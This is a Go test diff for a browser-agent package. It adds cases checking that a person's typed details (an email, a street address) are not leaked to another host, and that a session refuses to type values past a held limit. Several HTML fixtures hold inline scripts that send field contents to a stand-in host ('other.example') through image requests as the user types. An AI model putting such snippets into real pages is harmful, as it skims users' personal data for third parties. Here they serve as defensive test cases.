@@ -2,6 +2,8 @@ package browserworker
 
 import (
 	"context"
+	"errors"
+	"fmt"
 	"strings"
 	"testing"
 	"time"
@@ -93,6 +95,12 @@ func TestOnlyAPersonsDetailsAreHeldWhereTheyWereTyped(t *testing.T) {
 		{"the same words in a search box",
 			`<form id="f" action="/search"><input type="search" name="q" aria-label="Search"></form><script>const f = document.getElementById('f'); f.q.addEventListener('input', () => { new Image().src = 'https://other.example/suggest?q=' + encodeURIComponent(f.q.value) })</script>`,
 			"Search", "12 Rue des Lilas", true},
+		{"an email field in no form at all",
+			`<label for="e">Email</label><input id="e" type="email"><script>const e = document.getElementById('e'); e.addEventListener('input', () => { new Image().src = 'https://other.example/px?a=' + encodeURIComponent(e.value) })</script>`,
+			"Email", "ada@shop.example", false},
+		{"a plain line of a form whose address isn't https, so its mark says its host alone with no host and no kinds",
+			`<form id="f" method="post" action="http://shop.example/note"><input name="line" aria-label="Note"><input type="email" name="email" aria-label="Email"><button>Send</button></form><script>const f = document.getElementById('f'); f.line.addEventListener('input', () => { new Image().src = 'https://other.example/px?a=' + encodeURIComponent(f.line.value) })</script>`,
+			"Note", "Ring twice at the back", false},
 		{"a city's name, and a picture whose name only contains it",
 			`<form id="f" method="post" action="/ship"><input name="city" autocomplete="address-level2" aria-label="City"><button>Continue</button></form><script>const f = document.getElementById('f'); f.city.addEventListener('input', () => { new Image().src = 'https://other.example/' + f.city.value.toLowerCase() + '-skyline.jpg' })</script>`,
 			"City", "Paris", true},
@@ -126,5 +134,49 @@ func TestOnlyAPersonsDetailsAreHeldWhereTheyWereTyped(t *testing.T) {
 				t.Fatalf("left for another host: %v, want %v: %q (free %v, fill %v)", left, c.leaves, got, step.TypedFree, fillErr)
 			}
 		})
+	}
+}
+
+// A session that holds as many typed values as it may refuses a step that would
+// type a new one, and the step types nothing: the field stays empty.
+//
+// Fails when the session types the value though the fence refused to hold it.
+func TestAStepThatWouldTypeAValuePastWhatsHeldIsRefusedAndTypesNothing(t *testing.T) {
+	r := newFormRig(t)
+	r.page.Store(`<form id="f" method="post" action="/ship"><input name="street" autocomplete="street-address" aria-label="Street"><button>Continue</button></form>`)
+	ctx := context.Background()
+	p, err := r.sess.Open(ctx, "https://shop.example/p")
+	if err != nil {
+		t.Fatal(err)
+	}
+	var field string
+	for _, f := range p.Fields {
+		if f.Label == "Street" {
+			field = f.Ref
+		}
+	}
+	if field == "" {
+		t.Fatalf("no field: %+v", p.Fields)
+	}
+	for i := range typedMost {
+		if !r.sess.fence.typedOn(fmt.Sprintf("held value %d", i), "https://shop.example") {
+			t.Fatalf("value %d refused", i)
+		}
+	}
+	step := browser.Step{Fill: field, Value: "12 Rue des Lilas"}
+	step.TypedFree = browser.TypedFree(p, step)
+	_, err = r.sess.Do(ctx, step)
+	var refused *browser.StepRefusedError
+	if !errors.As(err, &refused) || refused.Code != browser.CodeBrowserDown {
+		t.Fatalf("the step answered %v, want %s", err, browser.CodeBrowserDown)
+	}
+	after, err := r.sess.Open(ctx, "https://shop.example/p")
+	if err != nil {
+		t.Fatal(err)
+	}
+	for _, f := range after.Fields {
+		if f.Label == "Street" && f.Value != "" {
+			t.Fatalf("the value was typed: %q", f.Value)
+		}
 	}
 }
